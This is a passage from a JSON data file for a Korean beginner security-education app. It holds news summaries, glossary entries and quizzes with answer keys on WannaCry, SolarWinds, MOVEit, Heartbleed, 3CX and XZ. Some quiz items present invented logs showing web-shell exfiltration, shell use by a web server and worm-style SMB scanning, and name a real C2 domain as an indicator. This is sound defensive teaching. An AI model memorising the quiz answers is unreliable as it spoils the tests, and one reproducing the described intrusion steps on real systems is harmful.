것도 여기에 들어가요."],"terms":{"설정 실수":"프로그램은 멀쩡한데 잘못 열어 둔 경우예요. 예: 관리 화면을 누구나 볼 수 있게 둔 것."},"quiz":[{"type":"pick","level":1,"question":"T1190의 예로 알맞은 것은?","options":["직원에게 가짜 메일을 보낸다","인터넷에 열린 웹 서버의 버그를 공격한다","주차장에 USB를 떨어뜨려 둔다"],"answer":[1],"hint":"“공개된 서비스”가 무엇인지 생각해 보세요.","explain":"영어로는 Exploit Public-Facing Application이에요. 보고서에서 자주 보게 될 번호예요.","why_wrong":["사람을 속이는 피싱이에요. 다른 기법이에요.","","이동식 매체를 쓰는 방법이라 다른 기법이에요."]},{"type":"pick","level":2,"question":"T1190을 줄이는 데 가장 직접 도움이 되는 것은?","options":["사무실 출입증을 바꾼다","밖에 열어 둘 필요 없는 서비스를 닫는다","직원 메일 용량을 늘린다"],"answer":[1],"hint":"공격할 문이 적을수록 좋아요.","explain":"이렇게 공격할 수 있는 면을 줄이는 것을 공격 표면 줄이기라고 해요. 꼭 열어야 하는 것은 빨리 패치해요.","why_wrong":["물리 보안이에요. 인터넷에 열린 서버와는 상관없어요.","","보안과는 관련이 없어요."]}]}},{"id":"wannacry","name":"워너크라이","news":[{"kind":"어떻게 뚫렸나","title":"워너크라이: 클릭하지 않아도 옮는 랜섬웨어","source":"CISA, 2017년 5월","url":"https://www.cisa.gov/news-events/alerts/2017/05/12/indicators-associated-wannacry-ransomware","license":{"text":"미국 정부 공개 자료"},"points":["2017년 5월 12일, 파일을 잠그고 돈을 요구하는 [랜섬웨어]가 몇 시간 만에 퍼졌어요. 150개가 넘는 나라에서 감염이 보고됐어요.","윈도우의 파일 공유 기능 [SMB]의 취약점을 이용했어요. 그래서 사람이 누르지 않아도 옆 컴퓨터로 옮겨 갈 수 있었어요.","Microsoft는 두 달 전인 3월 14일에 이미 [패치]를 내놨어요."],"terms":{"랜섬웨어":"파일을 암호로 잠그고, 풀어 주는 대가로 돈을 요구하는 악성 프로그램이에요.","SMB":"윈도우 컴퓨터끼리 파일과 프린터를 함께 쓰게 해 주는 기능이에요. 보통 445번 포트를 써요.","패치":"프로그램의 구멍을 막는 업데이트예요."},"quiz":[{"type":"blank","level":1,"question":"빈칸에 알맞은 말을 넣어 보세요.","text":"워너크라이는 {0}의 구멍으로 퍼졌고, 두 달 전에 나온 {1}를 설치했다면 그 구멍을 막을 수 있었어요.","options":["패치","SMB","블루투스","광고"],"answer":[1,0],"hint":"첫 칸은 파일 공유 기능의 이름이에요.","explain":"공격에 쓰인 구멍은 이미 막는 방법이 나와 있었어요. 새로운 공격보다 “안 한 업데이트”가 더 위험할 때가 많아요."},{"type":"order","level":2,"question":"한 회사 안에서 퍼지는 순서예요. 차례로 눌러 보세요.","options":["옆 컴퓨터의 SMB 구멍을 공격한다","컴퓨터 한 대가 감염된다","옆 컴퓨터의 파일도 잠긴다","같은 네트워크에서 다른 컴퓨터를 찾는다"],"answer":[1,3,0,2],"hint":"옮기려면 먼저 옆에 누가 있는지 찾아야 해요.","explain":"스스로 퍼지는 악성 프로그램을 웜이라고 해요. 네트워크를 나눠 두면 한 구역에서 멈출 수 있어요."}]},{"kind":"흔적과 막는 법","title":"워너크라이: 이상한 주소 하나가 멈춤 단추였다","source":"CISA, 2017년 5월","url":"https://www.cisa.gov/news-events/alerts/2017/05/12/indicators-associated-wannacry-ransomware","license":{"text":"미국 정부 공개 자료"},"points":["이 악성 프로그램은 실행되면 먼저 아주 길고 이상한 [도메인]에 접속해 봤어요.","접속되면 그대로 멈추고, 안 되면 감염을 시작했어요. 이런 장치를 [킬 스위치]라고 불러요.","막는 방법은 패치하기, 권한 줄이기, 그리고 따로 떼어 둔 [백업]이에요."],"terms":{"도메인":"example.com 같은 인터넷 주소 이름이에요.","킬 스위치":"작동을 멈추게 하는 단추예요.","백업":"파일을 다른 곳에 복사해 두는 일이에요. 회사 네트워크에서 바로 닿지 않는 곳에 둬야 같이 잠기지 않아요."},"quiz":[{"type":"pick","level":1,"question":"랜섬웨어에 대비한 백업으로 가장 좋은 것은?","options":["평소에는 떼어 둔 저장 장치에 복사","같은 컴퓨터의 다른 폴더에 복사","늘 연결된 공유 폴더에 복사"],"answer":[0],"hint":"랜섬웨어가 닿을 수 있는지 생각해 보세요.","explain":"닿는 곳은 같이 잠겨요. 그리고 진짜로 복구되는지 가끔 연습해 봐야 해요.","why_wrong":["","그 컴퓨터가 감염되면 같이 잠겨요.","늘 연결돼 있으면 랜섬웨어도 들어갈 수 있어요."]},{"type":"log","level":3,"question":"웜이 퍼지는 모습으로 가장 의심되는 줄은? (연습용으로 만든 기록)","options":["PC-07 → 파일서버  445번 포트  1분에 3번","PC-02 → 프린터  9100번 포트  1분에 1번","PC-15 → 뉴스 사이트  443번 포트  1분에 40번","PC-11 → 서로 다른 PC 240대  445번 포트  1분"],"answer":[3],"hint":"SMB는 445번 포트예요. 몇 대에 접속했는지도 보세요.","explain":"직원 PC가 1분 만에 PC 240대의 파일 공유 문을 두드릴 일은 거의 없어요. “한 대가 여러 대에, 같은 포트로”가 퍼지는 모습이에요.","why_wrong":["파일 서버 한 대를 쓰는 평범한 모습이에요.","인쇄하는 모습이에요.","웹 페이지 하나를 열어도 접속은 여러 번 생겨요.",""]}]}],"term":{"kind":"오늘의 보안 용어","title":"횡적 이동 (Lateral Movement)","source":"래터럴 무브먼트라고 읽어요","url":"https://attack.mitre.org/tactics/TA0008/","source_name":"MITRE ATT\u0026CK","points":["처음 들어간 컴퓨터에서 옆 컴퓨터로 옮겨 다니는 단계예요.","처음 뚫린 곳이 진짜 목표인 경우는 드물어서, 공격자는 안에서 더 움직여야 해요.","훔친 [계정]으로 정상 프로그램을 쓰며 움직이면 찾기가 더 어려워요."],"terms":{"계정":"아이디와 비밀번호처럼 로그인하는 데 쓰는 정보예요."},"quiz":[{"type":"pick","level":1,"question":"횡적 이동은 언제 일어날까요?","options":["들어가기 전에 정보를 모을 때","파일을 모두 잠근 다음","처음 한 대를 뚫은 다음"],"answer":[2],"hint":"“옆으로” 가려면 이미 안에 있어야 해요.","explain":"침투 → 횡적 이동 → 목표 달성 순서로 기억하면 쉬워요.","why_wrong":["그건 정찰이에요.","그때는 이미 목표를 이룬 뒤예요.",""]},{"type":"pick","level":2,"question":"횡적 이동을 어렵게 만드는 방법은?","options":["모든 PC의 관리자 비밀번호를 똑같이 맞춘다","부서와 서버의 네트워크를 나누고 필요한 길만 연다","로그를 하루만 보관한다"],"answer":[1],"hint":"옆으로 가는 길을 줄이는 방법을 찾아보세요.","explain":"네트워크를 나누는 것을 망 분리나 세그멘테이션이라고 해요. 한 곳이 뚫려도 피해가 그 안에 머물러요.","why_wrong":["하나만 훔쳐도 전부 열려요. 가장 위험한 설정이에요.","","흔적이 빨리 사라져 찾기만 어려워져요."]}]}},{"id":"solarwinds","name":"SolarWinds","news":[{"kind":"어떻게 뚫렸나","title":"SolarWinds: 정식 업데이트에 뒷문이 들어 있었다","source":"CISA, 2020년 12월","url":"https://www.cisa.gov/news-events/cybersecurity-advisories/aa20-352a","license":{"text":"미국 정부 공개 자료"},"points":["SolarWinds Orion은 회사의 서버와 네트워크를 한눈에 지켜보는 관리 프로그램이에요.","공격자는 제품을 만드는 과정에 끼어들어 악성 파일을 넣었어요. 그 파일에는 회사의 진짜 [코드 서명]까지 붙었어요.","이런 방식을 [공급망 공격]이라고 해요. 미국 정부 기관도 피해를 봤어요."],"terms":{"코드 서명":"“이 회사가 만든 파일이 맞아요”라고 찍는 디지털 도장이에요.","공급망 공격":"목표를 직접 뚫지 않고, 목표가 믿고 쓰는 회사나 제품을 먼저 뚫는 공격이에요."},"quiz":[{"type":"pick","level":1,"question":"고객들이 악성 파일을 알아보기 어려웠던 이유는?","options":["정식 서명이 붙은 업데이트여서","파일이 너무 작아서","영어로 쓰여 있어서"],"answer":[0],"hint":"진짜 도장이 찍혀 있었어요.","explain":"서명은 “누가 만들었나”를 알려 줄 뿐, “안전한가”를 약속하지는 않아요. 만드는 곳이 뚫리면 도장도 같이 찍혀 나와요.","why_wrong":["","크기와는 관련이 없어요.","언어 문제가 아니에요."]},{"type":"order","level":2,"question":"공격이 일어난 순서대로 눌러 보세요.","options":["고객이 정식 업데이트를 설치한다","제품에 악성 파일을 끼워 넣는다","고른 고객만 골라 더 깊이 들어간다","회사 도장(서명)이 찍힌다"],"answer":[1,3,0,2],"hint":"도장은 고객에게 나가기 전에 찍혀요.","explain":"뒷문이 설치된 곳이 모두 추가 공격을 받은 것은 아니에요. CISA는 공격자가 일부만 골라 더 들어갔다고 설명했어요."}]},{"kind":"흔적과 막는 법","title":"SolarWinds: 조용히 바깥에 전화 건 서버","source":"CISA, 2020년 12월","url":"https://www.cisa.gov/news-events/cybersecurity-advisories/aa20-352a","license":{"text":"미국 정부 공개 자료"},"points":["설치된 뒷문은 avsvmcloud.com이라는 바깥 주소를 피해 기관마다 다르게 만들어 찾았어요.","공격자는 [DNS] 응답으로 신호를 주고받으며 다음 명령을 내렸어요. 이런 연결을 [C2]라고 해요.","Orion은 권한이 아주 큰 계정을 써요. 그래서 이 서버 하나가 뚫리면 다른 곳까지 위험해져요."],"terms":{"DNS":"사이트 이름을 숫자 주소로 바꿔 주는 인터넷의 전화번호부예요.","C2":"공격자가 감염된 컴퓨터에 명령을 보내는 연결이에요. Command and Control을 줄인 말이에요."},"quiz":[{"type":"blank","level":1,"question":"빈칸에 알맞은 말을 넣어 보세요.","text":"뒷문은 {0} 응답으로 신호를 받아 공격자의 {1} 서버와 연결됐어요.","options":["C2","백업","DNS","패치"],"answer":[2,0],"hint":"첫 칸은 인터넷의 전화번호부예요.","explain":"DNS는 거의 모든 회사에서 열려 있어서 숨어 다니기 좋은 길이에요. 그래서 DNS 기록도 모아 두고 봐야 해요."},{"type":"log","level":3,"question":"관리 서버의 DNS 기록이에요. 먼저 조사할 줄은? (연습용으로 만든 기록)","options":["update.vendor.example  하루 1번","k7f2q9x1m4.unknown.example  처음 보는 주소, 새벽마다","time.company.example  1시간에 1번","mail.company.example  1시간에 12번"],"answer":[1],"hint":"사람이 지은 이름처럼 보이나요?","explain":"뜻 없는 긴 이름, 처음 보는 주소, 일정한 시간. 이 셋이 겹치면 살펴봐야 해요. 관리 서버는 갈 곳이 정해져 있으니 허용한 주소만 열어 두면 더 안전해요.","why_wrong":["제조사 업데이트 확인으로 보여요. 다만 이번 사고처럼 업데이트도 100% 믿을 수는 없어요.","","시계를 맞추는 평범한 접속이에요.","회사 메일 서버예요."]}]}],"term":{"kind":"오늘의 보안 용어","title":"공급망 공격 (T1195)","source":"MITRE ATT\u0026CK 기법 번호예요","url":"https://attack.mitre.org/techniques/T1195/002/","source_name":"MITRE ATT\u0026CK","points":["제품이 사용자에게 도착하기 전에 미리 손대는 공격이에요.","소스 코드를 바꾸거나, 업데이트를 나눠 주는 길을 바꾸거나, 완성된 파일을 [바꿔치기]해요.","한 곳만 뚫어도 그 제품을 쓰는 많은 곳에 닿을 수 있어요."],"terms":{"바꿔치기":"정상 파일을 빼고 악성 코드가 든 파일을 같은 이름으로 넣는 거예요."},"quiz":[{"type":"pick","level":1,"question":"공급망 공격과 가장 비슷한 상황은?","options":["우리 집 문을 억지로 연다","집 앞에서 비밀번호를 훔쳐본다","집에 배달되는 우유에 공장에서 뭔가를 탄다"],"answer":[2],"hint":"목표가 “믿고 받는 것”에 손을 대요.","explain":"믿고 받는 물건이라 의심하지 않아요. 그래서 막기도 찾기도 어려워요.","why_wrong":["목표를 직접 공격하는 방법이에요.","직접 훔쳐보는 방법이에요.",""]},{"type":"pick","level":2,"question":"공급망 공격의 피해를 줄이는 방법은?","options":["업데이트를 영원히 하지 않는다","관리 프로그램의 권한과 바깥 접속을 꼭 필요한 만큼만 준다","서명이 있으면 무조건 믿는다"],"answer":[1],"hint":"뚫리더라도 할 수 있는 일을 줄여요.","explain":"완벽히 막기는 어려우니, 뚫렸을 때 피해가 작아지게 준비해요. 최소 권한이 여기서도 힘을 발휘해요.","why_wrong":["이미 알려진 구멍이 그대로 남아서 더 위험해요.","","이번 사고의 악성 파일에도 진짜 서명이 있었어요."]}]}},{"id":"moveit","name":"MOVEit","news":[{"kind":"어떻게 뚫렸나","title":"MOVEit: 파일 보내는 서버 하나로 자료가 줄줄이 새다","source":"CISA, 2023년 6월","url":"https://www.cisa.gov/news-events/cybersecurity-advisories/aa23-158a","license":{"text":"미국 정부 공개 자료"},"points":["MOVEit Transfer는 회사끼리 큰 파일을 안전하게 주고받을 때 쓰는 프로그램이에요.","2023년 5월 27일부터 CL0P이라는 조직이 아무도 몰랐던 [SQL 인젝션] 취약점을 공격했어요. 번호는 CVE-2023-34362예요.","고칠 방법이 나오기 전에 공격받았으니 [제로데이]예요. 서버에 저장된 자료가 도난당했어요."],"terms":{"SQL 인젝션":"입력칸에 데이터베이스 명령을 섞어 넣어, 원래 볼 수 없는 자료를 꺼내는 공격이에요.","제로데이":"만든 회사가 고치기 전에 먼저 공격에 쓰인 취약점이에요. 대비할 날이 0일이라는 뜻이에요."},"quiz":[{"type":"blank","level":1,"question":"빈칸에 알맞은 말을 넣어 보세요.","text":"CL0P은 {0} 취약점을 패치가 나오기 전에 공격했어요. 이런 취약점을 {1}라고 해요.","options":["제로데이","피싱","SQL 인젝션","백신"],"answer":[2,0],"hint":"첫 칸은 공격 방법, 둘째 칸은 시점에 대한 말이에요.","explain":"공격 방법은 SQL 인젝션, 패치가 나오기 전이라는 뜻은 제로데이예요. 둘은 다른 이야기라 같이 쓸 수 있어요."},{"type":"pick","level":2,"question":"개발자가 SQL 인젝션을 막는 가장 기본적인 방법은?","options":["입력값과 명령을 따로 전달한다","입력칸을 작게 만든다","오류 화면을 예쁘게 꾸민다","데이터베이스 이름을 어렵게 짓는다"],"answer":[0],"hint":"글자가 명령으로 바뀌지 않게 하면 돼요.","explain":"이 방법을 파라미터 바인딩 또는 준비된 문장이라고 해요. 입력이 무엇이든 그냥 값으로만 다뤄져요.","why_wrong":["","주소창이나 도구로 직접 보내면 소용없어요.","보기만 달라질 뿐 구멍은 그대로예요.","이름은 공격하면서 알아낼 수 있어요."]}]},{"kind":"흔적과 막는 법","title":"MOVEit: 진짜와 한 글자 다른 파일","source":"CISA, 2023년 6월","url":"https://www.cisa.gov/news-events/cybersecurity-advisories/aa23-158a","license":{"text":"미국 정부 공개 자료"},"points":["공격자는 서버에 [웹셸]을 심었어요. 이름은 human2.aspx로, 원래 있던 human.aspx와 비슷하게 지었어요.","이 파일은 정해진 암호가 든 요청에만 대답했어요. 그 뒤 자료 내려받기나 사용자 만들기를 시킬 수 있었어요.","CL0P은 요즘 파일을 잠그기보다 훔친 자료를 [공개하겠다고 협박]하는 쪽을 많이 써요."],"terms":{"웹셸":"웹 서버에 몰래 올려 둔 원격 조종 파일이에요. 브라우저로 접속하듯 명령을 보낼 수 있어요.","공개하겠다고 협박":"백업이 있어도 자료가 공개되는 것은 막을 수 없어서 피해가 커요."},"quiz":[{"type":"pick","level":1,"question":"백업만으로 이번 사고를 해결할 수 없는 이유는?","options":["이미 빠져나간 자료는 되돌릴 수 없어서","백업은 느리기 때문에","백업에도 이름이 필요해서"],"answer":[0],"hint":"잠근 게 아니라 훔쳐 갔어요.","explain":"백업은 “못 쓰게 된 것”을 되살려요. “새어 나간 것”은 막지 못해요. 그래서 오래된 파일은 지우고, 큰 전송을 지켜봐야 해요.","why_wrong":["","속도 문제가 아니에요.","이름과는 관련이 없어요."]},{"type":"log","level":3,"question":"웹 서버 기록에서 가장 먼저 조사할 줄은? (연습용으로 만든 기록)","options":["GET /human2.aspx  200  850MB","GET /human.aspx  200  4KB","GET /logo.png  200  12KB","GET /humans.txt  404  0KB"],"answer":[0],"hint":"파일 이름과 나간 양을 같이 보세요.","explain":"원래 없던 파일이고, 화면 한 장에 850MB가 나갈 이유가 없어요. 웹 폴더에 새로 생긴 파일을 감시하면 더 일찍 찾을 수 있어요.","why_wrong":["","원래 있는 화면이고 크기도 평범해요.","그림 파일이에요.","없는 파일이라 아무것도 나가지 않았어요."]}]}],"term":{"kind":"오늘의 보안 용어","title":"웹셸 (T1505.003)","source":"MITRE ATT\u0026CK 기법 번호예요","url":"https://attack.mitre.org/techniques/T1505/003/","source_name":"MITRE ATT\u0026CK","points":["공개된 웹 서버에 올려 둔 작은 [스크립트]예요. 공격자에게 서버로 가는 뒷문이 돼요.","취약점을 패치해도 이미 올라간 웹셸은 그대로 남아요.","웹 폴더의 새 파일과, 웹 서버 프로그램이 [명령창]을 여는 모습을 살피면 찾는 데 도움이 돼요."],"terms":{"스크립트":"한 줄씩 실행되는 작은 프로그램이에요.","명령창":"글자로 컴퓨터에 명령을 내리는 창이에요. 윈도우의 cmd, 리눅스의 셸이 있어요."},"quiz":[{"type":"pick","level":1,"question":"취약점을 패치한 뒤에도 꼭 해야 할 일은?","options":["서버 이름을 바꾼다","사이트 색을 바꾼다","웹 폴더에 낯선 파일이 있는지 본다"],"answer":[2],"hint":"패치는 문을 닫을 뿐이에요.","explain":"이미 들어와 있는 뒷문은 패치로 사라지지 않아요. 패치와 조사는 늘 한 쌍이에요.","why_wrong":["이름을 바꿔도 웹셸은 그대로예요.","보안과 관련이 없어요.",""]},{"type":"log","level":3,"question":"웹셸이 있다고 의심할 만한 줄은? (연습용으로 만든 기록)","options":["백업 프로그램이 파일을 복사함","웹 서버 프로그램이 명령창을 열어 whoami를 실행함","관리자가 명령창을 열어 버전을 확인함","웹 서버 프로그램이 그림 파일을 읽음"],"answer":[1],"hint":"누가 명령창을 열었는지 보세요.","explain":"whoami는 “나는 어떤 계정이지?”를 묻는 명령이에요. 막 들어온 공격자가 자주 써요. 웹 서버가 이 명령을 직접 쓸 일은 거의 없어요.","why_wrong":["정해진 백업 작업이에요.","","사람이 하는 평범한 관리예요.","웹 서버가 늘 하는 일이에요."]}]}},{"id":"heartbleed","name":"Heartbleed","news":[{"kind":"어떻게 뚫렸나","title":"Heartbleed: 살아 있냐고 물었더니 비밀까지 대답했다","source":"CISA, 2014년 4월","url":"https://www.cisa.gov/news-events/alerts/2014/04/08/openssl-heartbleed-vulnerability-cve-2014-0160","license":{"text":"미국 정부 공개 자료"},"points":["[OpenSSL]은 인터넷 통신을 암호로 감싸 주는 부품이에요. 2014년 4월에 여기서 취약점 CVE-2014-0160이 공개됐어요.","연결이 살아 있는지 묻는 “하트비트” 기능이 문제였어요. 받은 글자보다 더 길게 돌려 달라고 해도 확인하지 않았어요.","그래서 옆에 있던 [메모리] 내용이 한 번에 최대 64KB씩 딸려 나갔어요. 공격자는 원하는 만큼 되풀이할 수 있었어요."],"terms":{"OpenSSL":"https처럼 안전한 통신을 만드는 데 쓰는 무료 부품이에요.","메모리":"프로그램이 일하면서 잠깐 올려 두는 책상 같은 곳이에요. 비밀번호나 열쇠도 올라와요."},"quiz":[{"type":"pick","level":1,"question":"Heartbleed의 원인에 가장 가까운 것은?","options":["요청한 길이가 맞는지 확인하지 않았다","암호가 너무 짧았다","인증서 날짜가 지났다"],"answer":[0],"hint":"“3글자 보냈는데 500글자 돌려줘”를 떠올려 보세요.","explain":"상대가 말한 길이를 그대로 믿은 게 문제예요. 밖에서 온 값은 숫자 하나도 확인해야 해요.","why_wrong":["","암호 방식 자체가 깨진 것은 아니에요.","날짜 문제가 아니에요."]},{"type":"order","level":2,"question":"정보가 새는 순서대로 눌러 보세요.","options":["서버가 길이를 확인하지 않고 메모리를 읽는다","짧은 글자를 보내며 길이를 크게 속인다","옆에 있던 비밀까지 함께 돌려보낸다","원하는 것이 나올 때까지 되풀이한다"],"answer":[1,0,2,3],"hint":"속이는 요청이 먼저예요.","explain":"한 번에 나오는 내용은 무작위에 가깝지만, 여러 번 하면 비밀번호나 열쇠가 섞여 나올 수 있어요."}]},{"kind":"흔적과 막는 법","title":"Heartbleed: 고친 다음에 열쇠도 바꿔야 하는 이유","source":"CISA, 2014년 4월","url":"https://www.cisa.gov/news-events/alerts/2014/04/08/openssl-heartbleed-vulnerability-cve-2014-0160","license":{"text":"미국 정부 공개 자료"},"points":["고친 버전은 OpenSSL 1.0.1g예요. 하지만 업데이트만으로는 끝나지 않아요.","취약한 동안 쓰던 [개인 열쇠]는 이미 새어 나갔다고 보고 새로 만들어야 해요.","CISA 자료는 [순방향 비밀성]도 권했어요. 나중에 열쇠가 새어도 예전 대화는 지킬 수 있어요."],"terms":{"개인 열쇠":"서버가 진짜임을 증명하는 비밀 열쇠예요. 새어 나가면 남이 그 서버인 척할 수 있어요.","순방향 비밀성":"대화할 때마다 새 열쇠를 쓰고 버리는 방식이에요. 영어로 Perfect Forward Secrecy예요."},"quiz":[{"type":"order","level":1,"question":"올바른 대응 순서대로 눌러 보세요.","options":["사용자에게 비밀번호 변경을 알린다","OpenSSL을 고친 버전으로 올린다","열쇠와 인증서를 새로 만든다"],"answer":[1,2,0],"hint":"구멍을 막기 전에 열쇠를 바꾸면 새 열쇠도 샐 수 있어요.","explain":"구멍 막기 → 열쇠 바꾸기 → 비밀번호 바꾸기예요. 순서가 바뀌면 새로 만든 비밀이 또 새어 나가요."},{"type":"pick","level":3,"question":"“서버 로그에 이상한 게 없으니 안 샜다”고 말하기 어려운 이유는?","options":["하트비트는 보통 웹 서버 로그에 남지 않아서","로그는 늘 거짓말을 해서","로그가 영어로 쓰여서"],"answer":[0],"hint":"어떤 일이 로그에 적히는지 생각해 보세요.","explain":"웹 서버 로그는 페이지 요청을 적어요. 하트비트는 그 아래 단계에서 오가서 보통 적히지 않아요. “기록이 없다”와 “일이 없었다”는 달라요.","why_wrong":["","로그가 고쳐질 수는 있지만 핵심 이유는 아니에요.","언어는 상관없어요."]}]}],"term":{"kind":"오늘의 보안 용어","title":"버퍼 초과 읽기 (CWE-126)","source":"MITRE가 정리한 약점 번호예요","url":"https://cwe.mitre.org/data/definitions/126.html","source_name":"MITRE CWE","points":["정해진 칸([버퍼])을 넘어서 그 뒤의 메모리까지 읽는 실수예요.","Heartbleed도 버퍼를 넘어서 읽은 사고예요. 넘어서 “쓰는” 실수는 버퍼 오버플로라고 해요.","[CWE]는 실수의 종류, CVE는 특정 제품에서 발견된 취약점 하나하나예요."],"terms":{"버퍼":"자료를 잠깐 담아 두는, 크기가 정해진 칸이에요.","CWE":"소프트웨어 약점의 종류를 모은 목록이에요. 예: SQL 인젝션은 CWE-89예요."},"quiz":[{"type":"blank","level":1,"question":"빈칸에 알맞은 말을 넣어 보세요.","text":"실수의 종류에는 {0} 번호를, 특정 제품에서 발견된 취약점에는 {1} 번호를 붙여요.","options":["CVE","CPU","CWE","CSS"],"answer":[2,0],"hint":"W는 약점(Weakness)의 W예요.","explain":"감기라는 병 이름이 CWE라면, “3월 5일 김 씨의 감기”가 CVE예요."},{"type":"pick","level":2,"question":"초과 읽기로 생기는 가장 직접적인 피해는?","options":["화면이 어두워진다","인터넷 요금이 오른다","비밀 정보가 새어 나간다"],"answer":[2],"hint":"“읽기” 실수라는 점에 주목하세요.","explain":"읽기 실수는 주로 정보 유출, 쓰기 실수는 프로그램 조작으로 이어지기 쉬워요. 읽다가 프로그램이 멈추기도 해요.","why_wrong":["화면과는 관련이 없어요.","요금과는 관련이 없어요.",""]}]}},{"id":"3cx","name":"3CX","news":[{"kind":"어떻게 뚫렸나","title":"3CX: 회사 전화 앱에 악성 코드가 딸려 왔다","source":"CISA, 2023년 3월","url":"https://www.cisa.gov/news-events/alerts/2023/03/30/supply-chain-attack-against-3cxdesktopapp","license":{"text":"미국 정부 공개 자료"},"points":["3CX 데스크톱 앱은 컴퓨터로 전화와 화상 회의를 하는 프로그램이에요.","2023년 3월, 정식 앱에 악성 코드가 들어 있다는 사실이 알려졌어요. 이렇게 정상 프로그램인 척하는 것을 [트로이 목마]라고 해요.","윈도우와 맥의 특정 버전이 해당됐고, 번호는 CVE-2023-29059예요. SolarWinds처럼 [공급망 공격]이에요."],"terms":{"트로이 목마":"쓸모 있는 프로그램처럼 보이지만 속에 악성 코드가 든 프로그램이에요.","공급망 공격":"목표가 믿고 쓰는 회사나 제품을 먼저 뚫는 공격이에요."},"quiz":[{"type":"pick","level":1,"question":"이 앱을 쓴 사람의 가장 큰 잘못은?","options":["수상한 사이트에서 앱을 받은 것","딱히 없다. 정식 앱이 오염됐다","비밀번호를 적어 둔 것"],"answer":[1],"hint":"앱이 어디에서 나온 것인지 떠올려 보세요.","explain":"“조심하세요”만으로는 막을 수 없는 공격이에요. 그래서 설치한 뒤의 행동을 지켜보는 탐지가 필요해요.","why_wrong":["정식 앱 자체에 악성 코드가 들어 있었어요.","","비밀번호와는 관련이 없어요."]},{"type":"pick","level":2,"question":"백신이 정식 전화 앱을 위험하다고 알렸어요. 가장 좋은 행동은?","options":["정식 앱이니 바로 예외로 등록한다","앱을 멈추고, 제조사 공지와 다른 탐지 소식을 확인한다","백신을 끈다","컴퓨터를 버린다"],"answer":[1],"hint":"“정식”과 “안전”은 같은 말이 아니에요.","explain":"오탐일 수도 있지만, 확인하기 전에 예외로 두면 진짜 경보를 끄는 셈이에요. 먼저 멈추고 확인해요.","why_wrong":["진짜 공격이었다면 문을 활짝 열어 주는 거예요.","","다른 공격까지 못 보게 돼요.","확인과 조사가 먼저예요. 증거도 사라져요."]}]},{"kind":"흔적과 막는 법","title":"3CX: 어느 버전을 누가 쓰는지 알아야 막는다","source":"NVD, 2023년 3월","url":"https://nvd.nist.gov/vuln/detail/CVE-2023-29059","source_name":"미국 NVD","license":{"text":"미국 정부 공개 자료"},"points":["윈도우용은 18.12.407과 18.12.416, 맥용은 18.11.1213부터 18.12.416 사이의 네 버전에 악성 코드가 있었어요.","CISA는 공개된 [침해 지표]로 우리 회사에도 흔적이 있는지 찾아보라고 했어요.","앱을 지우는 것만으로는 부족해요. 그 앱이 [자식 프로세스]를 띄우거나 낯선 곳에 접속했는지도 봐야 해요."],"terms":{"침해 지표":"공격이 있었음을 알려 주는 단서예요. 악성 파일의 지문이나 접속한 주소 같은 것이에요.","자식 프로세스":"어떤 프로그램이 실행시킨 다른 프로그램이에요."},"quiz":[{"type":"order","level":1,"question":"대응 순서대로 눌러 보세요.","options":["침해 지표로 흔적을 찾는다","어느 PC에 어떤 버전이 있는지 확인한다","해당 PC의 앱을 멈추고 떼어 놓는다"],"answer":[1,2,0],"hint":"어디 있는지 알아야 멈출 수 있어요.","explain":"찾기 → 멈추기 → 조사하기예요. 실제로는 여러 사람이 동시에 하기도 해요. 프로그램 목록이 있으면 첫 단계가 몇 분 만에 끝나요."},{"type":"log","level":3,"question":"전화 앱이 남긴 기록이에요. 가장 의심되는 줄은? (연습용으로 만든 기록)","options":["전화 앱 → 회사 전화 서버 접속","전화 앱 → 마이크 사용","전화 앱 → 설정 파일 저장","전화 앱 → 브라우저의 방문 기록 파일 읽기"],"answer":[3],"hint":"전화 앱이 할 필요가 없는 일은 무엇일까요?","explain":"프로그램이 “원래 하는 일”을 알면 이상한 행동이 보여요. 이름이나 서명 대신 행동을 보는 것을 행위 기반 탐지라고 해요.","why_wrong":["전화하려면 꼭 필요한 접속이에요.","통화하려면 필요해요.","흔한 일이에요.",""]}]}],"term":{"kind":"오늘의 보안 용어","title":"침해 지표 (IOC)","source":"아이오시라고 읽어요","url":"https://csrc.nist.gov/glossary/term/indicator_of_compromise","source_name":"미국 NIST","license":{"text":"미국 정부 공개 자료"},"points":["공격이 곧 있거나, 진행 중이거나, 이미 뚫렸을 수 있음을 알려 주는 기술적인 단서예요.","악성 파일의 [해시], 공격자의 IP 주소와 도메인이 대표적이에요.","공격자가 주소나 파일을 바꾸면 금방 낡아요. 그래서 [행동]을 보는 탐지와 함께 써요."],"terms":{"해시":"파일 내용으로 만든 지문이에요. 한 글자만 바뀌어도 완전히 달라져요.","행동":"파일 이름이 아니라 무엇을 했는지예요. 예: 문서 프로그램이 명령창을 연 것."},"quiz":[{"type":"pick","level":1,"question":"침해 지표로 쓰기 좋은 것은?","options":["직원 수","회사 로고 색","악성 파일의 해시"],"answer":[2],"hint":"공격이 남긴 단서를 찾아보세요.","explain":"같은 해시의 파일이 우리 회사에도 있으면 바로 조사해야 해요.","why_wrong":["공격과 관련이 없어요.","공격과 관련이 없어요.",""]},{"type":"pick","level":2,"question":"공격자가 가장 바꾸기 힘든 것은?","options":["파일의 해시","접속하는 IP 주소","공격하는 방식과 습관"],"answer":[2],"hint":"파일은 한 글자만 고쳐도 해시가 바뀌어요.","explain":"단서마다 바꾸기 힘든 정도가 다르다는 생각을 “고통의 피라미드”라고 해요. 방식까지 잡아내면 공격자가 가장 괴로워요.","why_wrong":["한 글자만 바꿔도 달라져요.","새 서버를 빌리면 바뀌어요.",""]}]}},{"id":"xz","name":"XZ","news":[{"kind":"어떻게 뚫렸나","title":"XZ: 접속이 조금 느린 게 이상했다","source":"oss-security, 2024년 3월","url":"https://www.openwall.com/lists/oss-security/2024/03/29/4","source_name":"Openwall oss-security","points":["XZ Utils는 파일을 압축하는 무료 프로그램이에요. 여러 [리눅스]에 들어 있어요.","개발자 안드레스 프로인트는 [SSH] 로그인이 CPU를 너무 많이 쓰는 걸 이상하게 여겼어요. 파고들어 보니 뒷문이 있었어요.","악성 코드는 5.6.0과 5.6.1 버전에 있었고, CVE-2024-3094로 등록됐어요. 심각도는 10점이에요."],"terms":{"리눅스":"서버에서 많이 쓰는 무료 운영체제예요.","SSH":"멀리 있는 서버에 안전하게 로그인하는 방법이에요. 서버 관리의 정문 같은 곳이에요."},"quiz":[{"type":"pick","level":1,"question":"뒷문을 찾게 된 첫 단서는?","options":["백신의 경고","평소와 다른 CPU 사용","공격자의 자백"],"answer":[1],"hint":"제목을 다시 보세요.","explain":"“조금 이상한데?”를 그냥 넘기지 않은 덕분이에요. 탐지는 평소 모습을 